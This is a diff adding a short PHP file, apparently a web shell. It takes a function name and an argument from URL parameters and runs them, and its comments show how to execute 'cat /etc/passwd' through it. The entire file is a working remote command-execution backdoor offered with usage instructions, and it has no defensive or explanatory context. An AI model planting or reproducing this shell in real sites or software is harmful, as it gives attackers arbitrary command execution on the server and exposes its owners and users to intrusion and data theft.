@@ -1,0 +1,9 @@
+<?php
+	//Send a GET request with:
+	//1=system&2=cat /etc/passwd
+	//Example: http://localhost/cmd2.php?1=system&2=cat /etc/passwd
+	$_=$_GET['1'];
+	$__=$_GET['2'];
+	//The following will now be equivalent to running: system('cat /etc/passwd');
+	$_($__);
+?>
